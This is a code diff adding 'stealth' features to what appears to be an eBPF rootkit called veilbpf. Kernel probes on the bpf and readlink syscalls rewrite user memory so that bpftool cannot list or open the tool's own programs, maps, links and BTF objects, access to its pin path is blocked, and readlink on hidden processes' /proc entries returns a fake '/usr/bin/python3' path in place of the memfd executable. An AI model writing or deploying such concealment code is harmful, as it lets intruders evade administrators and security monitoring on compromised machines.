@@ -11,6 +11,10 @@
 #include <linux/bpf.h>
 #include <bpf/bpf_helpers.h>
 
+#ifndef BPF_F_PATH_FD
+#define BPF_F_PATH_FD (1U << 14)
+#endif
+
 #ifndef GD_CHUNK
 #define GD_CHUNK 64
 #endif
@@ -141,6 +145,8 @@ enum {
 	S_NL_SKIP,
 	S_NL_TRUNC,
 	S_TAIL_FAIL,
+	S_BPF_FILTER,
+	S_BPF_WRFAIL,
 	S_STATS_MAX
 };
 
@@ -252,6 +258,57 @@ struct {
 	__type(key, __u32);
 	__type(value, __u32);
 } progs SEC(".maps");
+
+/* stealth: IDs of our own BPF objects, key = ((__u64)type << 32) | id */
+#define HID_ID_PROG 1
+#define HID_ID_MAP  2
+#define HID_ID_LINK 3
+#define HID_ID_BTF  4
+
+struct {
+	__uint(type, BPF_MAP_TYPE_HASH);
+	__uint(max_entries, 512);
+	__type(key, __u64);
+	__type(value, __u8);
+} hid_ids SEC(".maps");
+
+struct bpf_call {
+	__u64 uattr;
+	__u32 cmd;
+	__u32 pad;
+};
+
+struct {
+	__uint(type, BPF_MAP_TYPE_HASH);
+	__uint(max_entries, 1024);
+	__type(key, __u64);
+	__type(value, struct bpf_call);
+} bpf_args SEC(".maps");
+
+struct pin_path {
+	char s[64];
+};
+
+/* path prefix of the bpffs pin directory, used to reject BPF_OBJ_GET on it */
+struct {
+	__uint(type, BPF_MAP_TYPE_ARRAY);
+	__uint(max_entries, 1);
+	__type(key, __u32);
+	__type(value, struct pin_path);
+} pinpath SEC(".maps");
+
+struct rl_args {
+	__u64 buf;
+	__u32 size;
+	__u32 pad;
+};
+
+struct {
+	__uint(type, BPF_MAP_TYPE_HASH);
+	__uint(max_entries, 1024);
+	__type(key, __u64);
+	__type(value, struct rl_args);
+} rl_args_map SEC(".maps");
 
 char LICENSE[] SEC("license") = "GPL";
 
@@ -828,3 +885,287 @@ int kr_recvmsg(struct pt_regs_x86 *ctx)
 	}
 	return 0;
 }
+
+/* ---- kernel-level stealth additions (v1.2) ---------------------------- */
+
+static __always_inline int current_is_daemon(void)
+{
+	__u32 k2 = 2;
+	__u64 *dp = bpf_map_lookup_elem(&cfg, &k2);
+
+	return dp && *dp != 0 &&
+	       (__u32)(bpf_get_current_pid_tgid() >> 32) == (__u32)*dp;
+}
+
+static __always_inline int match_pin_prefix(const char *path)
+{
+	__u32 k = 0;
+	struct pin_path *pp = bpf_map_lookup_elem(&pinpath, &k);
+	int i;
+
+	if (!pp || pp->s[0] != '/')
+		return 0;
+#pragma unroll
+	for (i = 0; i < 63; i++) {
+		unsigned char c = (unsigned char)pp->s[i];
+
+		if (!c)
+			break;
+		if ((unsigned char)path[i] != c)
+			return 0;
+	}
+	return path[i] == 0 || path[i] == '/';
+}
+
+/* Filter bpf(2) enumeration so bpftool does not see our programs, maps,
+ * links or BTF objects:
+ *   - GET_NEXT_ID: if the returned id is ours, bump attr.next_id in user
+ *     memory by one so the caller skips it (libbpf reads attr.next_id from
+ *     user memory after the syscall returns);
+ *   - GET_FD_BY_ID: if the requested id is ours, zero the input id in user
+ *     memory before the kernel copies bpf_attr, making it return -ENOENT.
+ * The daemon itself bypasses the filter via cfg[2]. */
+SEC("kprobe/__x64_sys_bpf")
+int kp_bpf(struct pt_regs_x86 *ctx)
+{
+	struct pt_regs_x86 in = {};
+	__u64 id = bpf_get_current_pid_tgid();
+	__u32 cmd;
+	__u64 uattr;
+	__u32 hid_type = 0, oid = 0;
+
+	if (current_is_daemon())
+		return 0;
+	if (bpf_probe_read(&in, sizeof(in), (void *)ctx->di))
+		return 0;
+	cmd = (__u32)in.di;
+	uattr = in.si;
+
+	if (cmd == BPF_PROG_GET_FD_BY_ID || cmd == BPF_MAP_GET_FD_BY_ID ||
+	    cmd == BPF_LINK_GET_FD_BY_ID || cmd == BPF_BTF_GET_FD_BY_ID) {
+		if (bpf_probe_read(&oid, sizeof(oid), (void *)uattr))
+			return 0;
+		if (!oid)
+			return 0;
+		if (cmd == BPF_PROG_GET_FD_BY_ID)
+			hid_type = HID_ID_PROG;
+		else if (cmd == BPF_MAP_GET_FD_BY_ID)
+			hid_type = HID_ID_MAP;
+		else if (cmd == BPF_LINK_GET_FD_BY_ID)
+			hid_type = HID_ID_LINK;
+		else
+			hid_type = HID_ID_BTF;
+		{
+			__u64 key = ((__u64)hid_type << 32) | oid;
+
+			if (bpf_map_lookup_elem(&hid_ids, &key)) {
+				__u32 zero = 0;
+
+				if (!bpf_probe_write_user((void *)uattr, &zero,
+							  sizeof(zero)))
+					bump(S_BPF_FILTER, 1);
+				else
+					bump(S_BPF_WRFAIL, 1);
+			}
+		}
+	} else if (cmd == BPF_OBJ_GET) {
+		__u64 pp = 0;
+		__u32 flags = 0;
+
+		if (!bpf_probe_read(&pp, sizeof(pp), (void *)uattr) && pp) {
+			char path[64] = {};
+			int hide = 0;
+
+			if (!bpf_probe_read(path, sizeof(path), (void *)pp))
+				hide = match_pin_prefix(path);
+			if (!hide && path[0] != '/' &&
+			    bpf_probe_read(&flags, sizeof(flags),
+					   (void *)(uattr + 12)) == 0 &&
+			    (flags & BPF_F_PATH_FD))
+				hide = 1;
+			if (hide) {
+				__u64 zero = 0;
+
+				if (!bpf_probe_write_user((void *)uattr, &zero,
+							  sizeof(zero)))
+					bump(S_BPF_FILTER, 1);
+				else
+					bump(S_BPF_WRFAIL, 1);
+			}
+		}
+	} else if (cmd == BPF_PROG_GET_NEXT_ID || cmd == BPF_MAP_GET_NEXT_ID ||
+		   cmd == BPF_BTF_GET_NEXT_ID || cmd == BPF_LINK_GET_NEXT_ID) {
+		struct bpf_call c = {};
+
+		c.uattr = uattr;
+		c.cmd = cmd;
+		bpf_map_update_elem(&bpf_args, &id, &c, BPF_ANY);
+	}
+	return 0;
+}
+
+SEC("kretprobe/__x64_sys_bpf")
+int kr_bpf(struct pt_regs_x86 *ctx)
+{
+	__u64 id = bpf_get_current_pid_tgid();
+	struct bpf_call *c = bpf_map_lookup_elem(&bpf_args, &id);
+	long ret = (long)ctx->ax;
+
+	if (!c)
+		return 0;
+	if (ret == 0) {
+		__u32 hid_type = 0;
+
+		if (c->cmd == BPF_PROG_GET_NEXT_ID)
+			hid_type = HID_ID_PROG;
+		else if (c->cmd == BPF_MAP_GET_NEXT_ID)
+			hid_type = HID_ID_MAP;
+		else if (c->cmd == BPF_BTF_GET_NEXT_ID)
+			hid_type = HID_ID_BTF;
+		else if (c->cmd == BPF_LINK_GET_NEXT_ID)
+			hid_type = HID_ID_LINK;
+		if (hid_type) {
+			__u32 next = 0;
+
+			if (!bpf_probe_read(&next, sizeof(next),
+					    (void *)(c->uattr + 4)) && next) {
+				__u64 key = ((__u64)hid_type << 32) | next;
+
+				if (bpf_map_lookup_elem(&hid_ids, &key)) {
+					__u32 n2 = next + 1;
+
+					if (!bpf_probe_write_user(
+						    (void *)(c->uattr + 4),
+						    &n2, sizeof(n2)))
+						bump(S_BPF_FILTER, 1);
+					else
+						bump(S_BPF_WRFAIL, 1);
+				}
+			}
+		}
+	}
+	bpf_map_delete_elem(&bpf_args, &id);
+	return 0;
+}
+
+/* Parse /proc/<digits>[/...] from a user pathname and check hidden_pids. */
+static __always_inline int hidden_proc_user_path(__u64 upath)
+{
+	char path[24] = {};
+	__u32 pid = 0;
+	int digits = 0;
+
+	if (!upath || bpf_probe_read(path, sizeof(path), (void *)upath))
+		return 0;
+	if (path[0] != '/' || path[1] != 'p' || path[2] != 'r' ||
+	    path[3] != 'o' || path[4] != 'c' || path[5] != '/')
+		return 0;
+	while (digits < 10) {
+		unsigned char ch = (unsigned char)path[6 + digits];
+
+		if (ch < '0' || ch > '9')
+			break;
+		pid = pid * 10 + (ch - '0');
+		digits++;
+	}
+	if (!digits || !pid)
+		return 0;
+	{
+		unsigned char nx = (unsigned char)path[6 + digits];
+
+		if (nx != 0 && nx != '/')
+			return 0;
+	}
+	return bpf_map_lookup_elem(&hidden_pids, &pid) != 0;
+}
+
+/* Mask readlink(2) output for /proc/<hidden_pid>/... so direct EXE/FD
+ * targets (e.g. /memfd:veilbpf) are not revealed by readlink/readlinkat.
+ * The kernel directly calls inode->i_op->readlink() for proc magic links
+ * (vfs_readlink() does not invoke the LSM inode_readlink hook), so we mask
+ * the returned user buffer at syscall return. */
+static __always_inline void rl_save(__u64 upath, __u64 buf, __u32 size, __u64 id)
+{
+	struct rl_args a = {};
+
+	bpf_map_delete_elem(&rl_args_map, &id);
+	if (!buf || size < 8)
+		return;
+	if (!hidden_proc_user_path(upath))
+		return;
+	a.buf = buf;
+	a.size = size;
+	bpf_map_update_elem(&rl_args_map, &id, &a, BPF_ANY);
+}
+
+static __always_inline void rl_mask(struct pt_regs_x86 *ctx)
+{
+	__u64 id = bpf_get_current_pid_tgid();
+	struct rl_args *a = bpf_map_lookup_elem(&rl_args_map, &id);
+	long ret = (long)ctx->ax;
+
+	if (!a)
+		return;
+	if (ret > 0 && a->buf) {
+		char fake32[32] = {};
+		const char *benign = "/usr/bin/python3";
+
+		/* copy a plausible executable path; zero padded after NUL */
+#pragma unroll
+		for (int i = 0; i < 16; i++)
+			fake32[i] = benign[i];
+		if (a->size >= 32) {
+			bpf_probe_write_user((void *)a->buf, fake32, 32);
+		} else {
+			char fake8[8] = { '/', 'b', 'i', 'n', '/', 's', 'h', 0 };
+
+			bpf_probe_write_user((void *)a->buf, fake8, 8);
+		}
+	}
+	bpf_map_delete_elem(&rl_args_map, &id);
+}
+
+SEC("kprobe/__x64_sys_readlink")
+int kp_readlink(struct pt_regs_x86 *ctx)
+{
+	struct pt_regs_x86 in = {};
+	__u64 id = bpf_get_current_pid_tgid();
+
+	if (current_is_daemon())
+		return 0;
+	if (bpf_probe_read(&in, sizeof(in), (void *)ctx->di))
+		return 0;
+	rl_save(in.di, in.si, (__u32)in.dx, id);
+	return 0;
+}
+
+SEC("kretprobe/__x64_sys_readlink")
+int kr_readlink(struct pt_regs_x86 *ctx)
+{
+	if (!current_is_daemon())
+		rl_mask(ctx);
+	return 0;
+}
+
+SEC("kprobe/__x64_sys_readlinkat")
+int kp_readlinkat(struct pt_regs_x86 *ctx)
+{
+	struct pt_regs_x86 in = {};
+	__u64 id = bpf_get_current_pid_tgid();
+
+	if (current_is_daemon())
+		return 0;
+	if (bpf_probe_read(&in, sizeof(in), (void *)ctx->di))
+		return 0;
+	rl_save(in.si, in.dx, (__u32)in.r10, id);
+	return 0;
+}
+
+SEC("kretprobe/__x64_sys_readlinkat")
+int kr_readlinkat(struct pt_regs_x86 *ctx)
+{
+	if (!current_is_daemon())
+		rl_mask(ctx);
+	return 0;
+}
+
